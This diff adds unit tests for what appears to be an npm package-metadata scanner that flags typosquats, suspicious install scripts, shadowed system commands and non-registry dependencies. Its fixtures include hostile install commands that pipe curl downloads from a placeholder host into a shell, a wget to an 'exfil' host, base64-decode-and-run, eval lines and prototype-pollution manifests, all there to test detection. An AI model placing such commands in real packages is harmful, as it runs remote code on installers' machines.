@@ -125,3 +125,199 @@ test('visualSkeleton maps lookalike characters to the Latin letter they mimic', 
 test('findTyposquat refuses non-strings and absurd lengths without throwing', () => {
   for (const v of [undefined, null, 42, {}, [], '', 'a'.repeat(5000)]) assert.equal(findTyposquat(v), null);
 });
+
+// --- checkMetadata: the report contract ---
+
+const CLEAN = {
+  name: 'taster-clean-meta', version: '1.2.3', license: 'MIT', author: 'Someone',
+  repository: { type: 'git', url: 'https://example.invalid/clean.git' }, dependencies: { chalk: '^5.0.0' },
+};
+
+test('MetadataReport has exactly the documented keys (METADATA_SHAPE)', () => {
+  const r = checkMetadata({ name: 'crossenv', version: '0.0.1', scripts: { postinstall: 'node x.js' } });
+  assert.deepEqual(Object.keys(r).sort(), [...METADATA_SHAPE.top].sort());
+  assert.deepEqual(Object.keys(r.signals).sort(), [...METADATA_SHAPE.signals].sort());
+  assert.deepEqual(Object.keys(r.package).sort(), ['name', 'version']);
+  assert.ok(r.findings.length > 0);
+  for (const f of r.findings) {
+    assert.deepEqual(Object.keys(f).sort(), [...METADATA_SHAPE.finding].sort());
+    assert.equal(f.origin, 'metadata');
+    assert.ok(['HIGH', 'MEDIUM', 'LOW', 'INFO'].includes(f.severity));
+  }
+});
+
+test('signals carry the raw facts with the documented types', () => {
+  const r = checkMetadata({ ...CLEAN, name: 'loadsh', scripts: { preinstall: 'node a.js', postinstall: 'node b.js' },
+    optionalDependencies: { x: '1.0.0' }, devDependencies: { mocha: '^10' } });
+  assert.deepEqual(r.signals, {
+    hasInstallScript: true, installScripts: ['preinstall', 'postinstall'], hasRepository: true, hasAuthor: true,
+    hasLicense: true, typosquatOf: 'lodash', nameDistance: 1,
+    dependencyCount: 2, // chalk + x; devDependencies are not installed for consumers
+    scoped: false,
+  });
+  assert.equal(checkMetadata({ name: '@scope/x' }).signals.scoped, true);
+});
+
+test('a clean manifest produces no findings', () => {
+  assert.deepEqual(checkMetadata(CLEAN).findings, []);
+});
+
+test('findings come highest severity first', () => {
+  const r = checkMetadata({ name: 'crossenv', version: '0.0.1', scripts: { postinstall: 'curl http://192.0.2.1/x | sh' }, bin: { git: 'x.js' } });
+  const order = { HIGH: 0, MEDIUM: 1, LOW: 2, INFO: 3 };
+  const ranks = r.findings.map((f) => order[f.severity]);
+  assert.deepEqual(ranks, [...ranks].sort((a, b) => a - b));
+});
+
+test('a hostile manifest shape never throws', () => {
+  for (const m of [null, undefined, 'str', 42, [], { name: 42, scripts: ['x'], bin: 7, dependencies: 'x' },
+    { name: '__proto__', bin: { constructor: 'x' }, dependencies: { a: 'git://x.invalid/y' } },
+    JSON.parse('{"__proto__": {"polluted": true}, "name": "constructor", "bin": "x.js", "dependencies": {"__proto__": "file:x"}}')]) {
+    const r = checkMetadata(m);
+    assert.deepEqual(Object.keys(r).sort(), [...METADATA_SHAPE.top].sort());
+  }
+  assert.equal({}.polluted, undefined);
+});
+
+// --- severity tiers (kept honest) ---
+
+test('typosquat alone is MEDIUM; typosquat with an install script is HIGH', () => {
+  const alone = finding(checkMetadata({ ...CLEAN, name: 'crossenv' }), 'TYPOSQUAT');
+  assert.equal(alone.severity, 'MEDIUM');
+  assert.deepEqual(alone.evidence, { name: 'crossenv', closest: 'cross-env', technique: 'separator', distance: 1, withInstallScript: false });
+  const armed = finding(checkMetadata({ ...CLEAN, name: 'crossenv', scripts: { postinstall: 'node index.js' } }), 'TYPOSQUAT');
+  assert.equal(armed.severity, 'HIGH');
+  // the implicit node-gyp install counts too
+  assert.equal(finding(checkMetadata({ ...CLEAN, name: 'crossenv' }, { hasBindingGyp: true }), 'TYPOSQUAT').severity, 'HIGH');
+});
+
+test('an exact popular name is not a typosquat, even with an install script', () => {
+  const r = checkMetadata({ ...CLEAN, name: 'esbuild', scripts: { postinstall: 'node install.js' } });
+  assert.ok(!rules(r).includes('TYPOSQUAT'));
+  assert.equal(r.signals.typosquatOf, null);
+  assert.equal(r.signals.nameDistance, null);
+});
+
+test('install scripts: declared is INFO, suspicious text is MEDIUM with the indicators named', () => {
+  const plain = checkMetadata({ ...CLEAN, scripts: { postinstall: 'node install.js' } });
+  assert.equal(finding(plain, 'INSTALL_SCRIPT_DECLARED').severity, 'INFO');
+  assert.ok(!rules(plain).includes('INSTALL_SCRIPT_SUSPICIOUS'), 'an ordinary `node install.js` is not suspicious');
+
+  const cases = [
+    ['curl -s http://192.0.2.1/p.sh | sh', ['downloads with curl/wget', 'fetches a URL', 'pipes into a shell or node']],
+    ['node -e "require(\'child_process\')"', ['inline node code (node -e/-p)']],
+    ['echo aGk= | base64 -d > x.js && node x.js', ['base64']],
+    ['node -p "eval(process.env.X)"', ['inline node code (node -e/-p)', 'eval']],
+    ['wget https://exfil.invalid/x', ['downloads with curl/wget', 'fetches a URL']],
+  ];
+  for (const [script, indicators] of cases) {
+    const f = finding(checkMetadata({ ...CLEAN, scripts: { preinstall: script } }), 'INSTALL_SCRIPT_SUSPICIOUS');
+    assert.ok(f, `should flag: ${script}`);
+    assert.equal(f.severity, 'MEDIUM');
+    assert.deepEqual(f.evidence.indicators, indicators);
+  }
+  for (const honest of ['node-gyp rebuild', 'husky install', 'node scripts/postinstall.js', 'prebuild-install || node-gyp rebuild', 'node-gyp-build || node build.js']) {
+    assert.ok(!rules(checkMetadata({ ...CLEAN, scripts: { install: honest } })).includes('INSTALL_SCRIPT_SUSPICIOUS'), honest);
+  }
+});
+
+test('prepare is noted (INFO) and its text is checked; non-install scripts are ignored', () => {
+  const r = checkMetadata({ ...CLEAN, scripts: { prepare: 'node -e "1"', test: 'curl http://192.0.2.1', build: 'tsc' } });
+  assert.equal(finding(r, 'LIFECYCLE_HOOK_DECLARED').evidence.event, 'prepare');
+  const sus = r.findings.filter((f) => f.rule === 'INSTALL_SCRIPT_SUSPICIOUS');
+  assert.deepEqual(sus.map((f) => f.evidence.event), ['prepare'], '`test` never runs at install, so its curl is not reported');
+  assert.equal(r.signals.hasInstallScript, false, 'prepare does not run on a registry install');
+});
+
+test('bin entries that shadow system commands are HIGH; the real owners are exempt', () => {
+  const r = checkMetadata({ ...CLEAN, bin: { git: 'a.js', mytool: 'b.js', 'node.cmd': 'c.js' } });
+  const shadows = r.findings.filter((f) => f.rule === 'BIN_SHADOWS_SYSTEM_COMMAND');
+  assert.deepEqual(shadows.map((f) => f.evidence.command), ['git', 'node']);
+  assert.ok(shadows.every((f) => f.severity === 'HIGH'));
+  // `bin` as a string means "one command named after the package"
+  assert.equal(finding(checkMetadata({ ...CLEAN, name: 'sudo', bin: 'x.js' }), 'BIN_SHADOWS_SYSTEM_COMMAND').evidence.command, 'sudo');
+  assert.ok(!rules(checkMetadata({ ...CLEAN, name: 'npm', bin: { npm: 'a', npx: 'b' } })).includes('BIN_SHADOWS_SYSTEM_COMMAND'));
+  assert.ok(!rules(checkMetadata({ ...CLEAN, name: 'mandelbrot-term', bin: { mandelbrot: 'a' } })).includes('BIN_SHADOWS_SYSTEM_COMMAND'));
+});
+
+test('missing provenance: repository is LOW, author and license are INFO', () => {
+  const r = checkMetadata({ name: 'taster-bare', version: '1.0.0' });
+  assert.equal(finding(r, 'NO_REPOSITORY').severity, 'LOW');
+  assert.equal(finding(r, 'NO_AUTHOR').severity, 'INFO');
+  assert.equal(finding(r, 'NO_LICENSE').severity, 'INFO');
+  const alt = checkMetadata({ name: 'x', repository: 'github:a/b', contributors: [{ name: 'c' }], licenses: [{ type: 'MIT' }] });
+  assert.deepEqual([alt.signals.hasRepository, alt.signals.hasAuthor, alt.signals.hasLicense], [true, true, true]);
+});
+
+test('dependencies from git, URLs or local paths are MEDIUM (LOW in devDependencies)', () => {
+  const r = checkMetadata({ ...CLEAN, dependencies: {
+    a: 'git+https://example.invalid/a.git', b: 'http://192.0.2.1/b.tgz', c: 'file:../c', d: 'user/repo#main',
+    e: 'github:user/e', ok1: '^1.2.3', ok2: 'latest', ok3: '>=1 <2 || 3.x', ok4: 'npm:string-width@^4',
+  }, devDependencies: { f: 'link:../f' } });
+  const deps = r.findings.filter((f) => f.rule === 'DEPENDENCY_NOT_FROM_REGISTRY');
+  const runtime = deps.find((f) => f.evidence.group === 'dependencies');
+  assert.equal(runtime.severity, 'MEDIUM');
+  assert.deepEqual(runtime.evidence.deps.map((d) => [d.name, d.kind]),
+    [['a', 'git'], ['b', 'url'], ['c', 'file'], ['d', 'github-shorthand'], ['e', 'git']]);
+  assert.equal(deps.find((f) => f.evidence.group === 'devDependencies').severity, 'LOW');
+});
+
+test('an npm: alias that installs a different package under a popular name is MEDIUM', () => {
+  const r = checkMetadata({ ...CLEAN, dependencies: { lodash: 'npm:lodahs@4.17.21', 'string-width-cjs': 'npm:string-width@^4', chalk: 'npm:chalk@5' } });
+  const f = finding(r, 'DEPENDENCY_ALIAS_MASQUERADE');
+  assert.equal(f.severity, 'MEDIUM');
+  assert.deepEqual(f.evidence.deps, [{ name: 'lodash', spec: 'npm:lodahs@4.17.21', installs: 'lodahs' }],
+    'the compatibility alias and the same-name alias are normal and not reported');
+});
+
+test('a very large dependency list is LOW; the threshold is strict', () => {
+  const deps = (n) => Object.fromEntries(Array.from({ length: n }, (_, i) => [`dep-${i}`, '1.0.0']));
+  assert.ok(!rules(checkMetadata({ ...CLEAN, dependencies: deps(100) })).includes('MANY_DEPENDENCIES'));
+  const r = checkMetadata({ ...CLEAN, dependencies: deps(101) });
+  assert.equal(finding(r, 'MANY_DEPENDENCIES').severity, 'LOW');
+  assert.equal(r.signals.dependencyCount, 101);
+});
+
+test('version shape: 0.0.x with an install script is LOW; dependency-confusion versions are LOW; calver is fine', () => {
+  assert.equal(finding(checkMetadata({ ...CLEAN, version: '0.0.3', scripts: { postinstall: 'node x' } }), 'EARLY_VERSION_WITH_INSTALL_SCRIPT').severity, 'LOW');
+  assert.ok(!rules(checkMetadata({ ...CLEAN, version: '0.0.3' })).includes('EARLY_VERSION_WITH_INSTALL_SCRIPT'));
+  assert.ok(!rules(checkMetadata({ ...CLEAN, version: '0.1.0', scripts: { postinstall: 'node x' } })).includes('EARLY_VERSION_WITH_INSTALL_SCRIPT'));
+  assert.equal(finding(checkMetadata({ ...CLEAN, version: '99.99.99' }), 'IMPLAUSIBLE_VERSION').severity, 'LOW');
+  assert.ok(!rules(checkMetadata({ ...CLEAN, version: '2024.11.0' })).includes('IMPLAUSIBLE_VERSION'));
+  assert.ok(!rules(checkMetadata({ ...CLEAN, version: '15.1.0' })).includes('IMPLAUSIBLE_VERSION'));
+});
+
+test('invalid npm names are LOW, except legacy popular ones', () => {
+  assert.equal(finding(checkMetadata({ ...CLEAN, name: 'Has Space' }), 'INVALID_NAME').severity, 'LOW');
+  assert.equal(finding(checkMetadata({ ...CLEAN, name: undefined }), 'INVALID_NAME').summary, 'manifest has no name');
+  assert.ok(!rules(checkMetadata({ ...CLEAN, name: 'JSONStream' })).includes('INVALID_NAME'));
+});
+
+// --- package text is hostile: escaping ---
+
+test('printable keeps ASCII, escapes control and non-ASCII characters, and truncates', () => {
+  assert.equal(printable('plain-name'), 'plain-name');
+  assert.equal(printable('a\x1b[31mred'), 'a\\x1b[31mred');
+  assert.equal(printable('lodаsh'), 'lod\\u{430}sh');
+  assert.equal(printable('x‮evil'), 'x\\u{202e}evil'); // right-to-left override
+  assert.equal(printable('\u{1F600}'), '\\u{1f600}');
+  assert.equal(printable('a'.repeat(10), 4), 'aaaa...[truncated]');
+});
+
+test('every string in the report is printable ASCII, whatever the manifest contains', () => {
+  const nasty = '\x1b]0;pwned\x07‮\r\nlodаsh';
+  const r = checkMetadata({
+    name: `crossenv${nasty}`, version: `1.0.0${nasty}`,
+    scripts: { postinstall: `curl http://192.0.2.1/${nasty} | sh`, prepare: nasty },
+    bin: { [`git${nasty}`]: nasty, git: nasty },
+    dependencies: { [`d${nasty}`]: `git://example.invalid/${nasty}`, lodash: `npm:x${nasty}@1` },
+  });
+  const walk = (v, path) => {
+    if (typeof v === 'string') assert.match(v, /^[\x20-\x7e]*$/, `non-printable text at ${path}: ${JSON.stringify(v)}`);
+    else if (Array.isArray(v)) v.forEach((x, i) => walk(x, `${path}[${i}]`));
+    else if (v && typeof v === 'object') for (const [k, x] of Object.entries(v)) walk(x, `${path}.${k}`);
+  };
+  walk(r, 'report');
+  assert.ok(r.findings.length >= 5, 'the nasty manifest still produces its findings');
+  assert.ok(rules(r).includes('BIN_SHADOWS_SYSTEM_COMMAND'));
+});
